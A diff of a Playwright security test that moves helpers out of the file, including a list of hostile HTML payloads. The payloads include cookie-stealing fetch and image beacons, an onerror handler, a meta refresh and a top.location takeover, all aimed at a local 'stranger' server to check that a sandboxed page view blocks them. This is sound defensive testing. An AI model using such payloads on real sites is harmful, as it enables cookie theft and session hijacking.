@@ -1,71 +1,34 @@
 // A page that wants to do harm, shown as Corpo shows the pages of the Designer: from the second address, in a frame of the
 // signed-in app, in a real browser. It is put into the data folder by hand, because save_direction would never take it.
-import { createHash } from 'node:crypto'
-import { writeFileSync } from 'node:fs'
-import { createRequire } from 'node:module'
-import { createServer, type Server } from 'node:http'
-import type { AddressInfo } from 'node:net'
-import { join } from 'node:path'
 import type { Page } from '@playwright/test'
 import type { PageLinkAnswer } from '../../server/src/api-types.ts'
+import { HARM, inDatabase, keep, startStranger, stopStranger, whole, type Stranger } from './support/hostile.ts'
 import { expect, signIn, test as base, untilState } from './support/test.ts'
 
-/** A stranger's server. It writes down every request that reaches it. */
-interface Stranger { origin: string; heard: string[]; pages: Map<string, string>; server: Server }
 const test = base.extend<{ stranger: Stranger }>({
   stranger: async ({}, use) => {
-    const s: Stranger = { origin: '', heard: [], pages: new Map(), server: createServer((req, res) => {
-      const page = s.pages.get(req.url ?? '')
-      if (page !== undefined) return void res.writeHead(200, { 'content-type': 'text/html' }).end(page)
-      // Only the browser itself asks for that, for the tab of the test.
-      if (req.url !== '/favicon.ico') s.heard.push(`${req.method} ${req.url}`)
-      res.writeHead(200, { 'content-type': 'text/css', 'access-control-allow-origin': '*' }).end('')
-    }) }
-    await new Promise<void>(done => s.server.listen(0, '127.0.0.1', done))
-    s.origin = `http://127.0.0.1:${(s.server.address() as AddressInfo).port}`
+    const s = await startStranger()
     await use(s)
-    s.server.closeAllConnections()
-    s.server.close()
+    stopStranger(s)
   },
   // These pages break the rules on purpose, and the browser says so in the console.
   trouble: async ({}, use) => { await use({ rules: [], errors: [], elsewhere: [], network: [] }) },
 })
 
-const Database = createRequire(new URL('../../server/package.json', import.meta.url))('better-sqlite3') as new (path: string) => { prepare(sql: string): { run(...args: unknown[]): void; get(...args: unknown[]): unknown }; close(): void }
-
 let made = 0
 /** Saves the page as a direction of the first task. Returns the id of its version. */
 function plant(dir: string, html: string): string {
   const id = `planted-${++made}`
-  const content = Buffer.from(html)
-  const sha = createHash('sha256').update(content).digest('hex')
-  writeFileSync(join(dir, 'files', sha), content)
-  const db = new Database(join(dir, 'corpo.db'))
-  try {
+  const { sha, size } = keep(dir, html)
+  inDatabase(dir, db => {
     const run = db.prepare('select r.id run, r.task_id task, t.project_id project from run r join task t on t.id=r.task_id limit 1').get() as { run: string; task: string; project: string }
     db.prepare('insert into file(id,project_id,path) values(?,?,?)').run(`file-${id}`, run.project, `design/${id}.html`)
-    db.prepare('insert into file_version(id,file_id,version,sha256,size,task_id,run_id,created_at) values(?,?,1,?,?,?,?,1)').run(id, `file-${id}`, sha, content.length, run.task, run.run)
+    db.prepare('insert into file_version(id,file_id,version,sha256,size,task_id,run_id,created_at) values(?,?,1,?,?,?,?,1)').run(id, `file-${id}`, sha, size, run.task, run.run)
     db.prepare(`insert into direction(file_version_id,task_id,letter,name,line) values(?,?,'A','x','x')`).run(id, run.task)
-  } finally { db.close() }
+  })
   return id
 }
 const linkTo = async (page: Page, id: string) => await (await page.request.get(`/api/pages/${id}`)).json() as PageLinkAnswer
-
-/** Each one tries to reach the stranger in its own way. `click` presses what a visitor could press. */
-const HARM: [name: string, html: (o: string) => string, click?: true][] = [
-  ['a script', o => `<script>fetch('${o}/script?c=' + encodeURIComponent(document.cookie)); new Image().src='${o}/image?c=' + document.cookie</script>`],
-  ['an event attribute', o => `<img src="data:x" onerror="new Image().src='${o}/event'">`],
-  ['an outside picture', o => `<img src="${o}/picture.png">`],
-  ['an outside style and font', o => `<link rel="stylesheet" href="${o}/style.css"><style>@import "${o}/import.css"; @font-face{font-family:x;src:url(${o}/font.woff)} body{font-family:x;background:url(${o}/background.png)}</style>text`],
-  ['a form', o => `<form action="${o}/form" method="get"><input name="a" value="b"><button id="go">Send</button></form>`, true],
-  ['a refresh', o => `<meta http-equiv="refresh" content="0;url=${o}/refresh">`],
-  ['a frame of its own', o => `<iframe src="${o}/frame"></iframe><object data="${o}/object"></object><embed src="${o}/embed">`],
-  ['a link that leaves', o => `<a id="go" href="${o}/link">Go</a>`, true],
-  ['a link for the whole window', o => `<a id="go" target="_top" href="${o}/top">Go</a>`, true],
-  ['a link for a new window', o => `<a id="go" target="_blank" href="${o}/blank">Go</a>`, true],
-  ['a script that takes over the window', o => `<script>top.location='${o}/takeover'</script>`],
-]
-const whole = (inside: string) => `<!doctype html><html><head><title>x</title></head><body><h1 id="seen">Page</h1>${inside}</body></html>`
 
 async function show(page: Page, url: string): Promise<void> {
   await page.evaluate(async src => {
